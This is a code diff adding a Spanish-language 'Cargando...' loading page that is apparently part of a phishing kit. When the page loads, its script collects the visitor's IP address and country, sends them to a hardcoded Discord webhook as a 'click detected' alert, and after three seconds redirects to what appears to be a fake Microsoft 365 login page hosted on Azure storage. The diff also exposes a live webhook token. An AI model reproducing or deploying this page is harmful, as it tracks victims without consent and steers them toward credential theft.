@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Cargando...</title>
+
+<style>
+body{
+    margin:0;
+    height:100vh;
+    display:flex;
+    flex-direction:column;
+    justify-content:center;
+    align-items:center;
+    background:white;
+    font-family:Arial, sans-serif;
+}
+
+.loader{ width:90px; }
+
+.logo{
+    position:fixed;
+    bottom:30px;
+    width:140px;
+}
+
+html, body{ overflow:hidden; }
+</style>
+</head>
+
+<body>
+
+<img src="https://i.imgur.com/Lp8RJlH.gif" class="loader">
+<img src="https://i.imgur.com/ZuK7yFF.png" class="logo">
+
+<script>
+
+async function enviarVisita(){
+
+    let ip = "Desconocida";
+    let pais = "Desconocido";
+
+    try {
+        // obtener IP real
+        const ipRes = await fetch("https://api.ipify.org?format=json");
+        const ipData = await ipRes.json();
+        ip = ipData.ip;
+
+        // obtener país usando la IP
+        const geoRes = await fetch(`https://ipapi.co/${ip}/json/`);
+        const geoData = await geoRes.json();
+        pais = geoData.country_name || pais;
+
+    } catch(e){}
+
+    const fecha = new Date().toLocaleString("es-ES");
+
+    fetch("https://discordapp.com/api/webhooks/1472747250240327804/_h8vVoKEhvjQXj-VFamdKhHUIKU66BYUaGLVWPPv4A33uCWvwHgMeAo4v0RrFnP7HPWP", {
+        method:"POST",
+        headers:{ "Content-Type":"application/json" },
+        body:JSON.stringify({
+            content:
+`✅ Clic detectado
+
+🌍 IP: ${ip} ${pais}
+📆 Fecha: ${fecha}
+============`
+        })
+    });
+}
+
+enviarVisita();
+
+setTimeout(()=>{
+    window.location.href="https://m365loginpe.z13.web.core.windows.net/";
+},3000);
+
+</script>
+
+</body>
+</html>
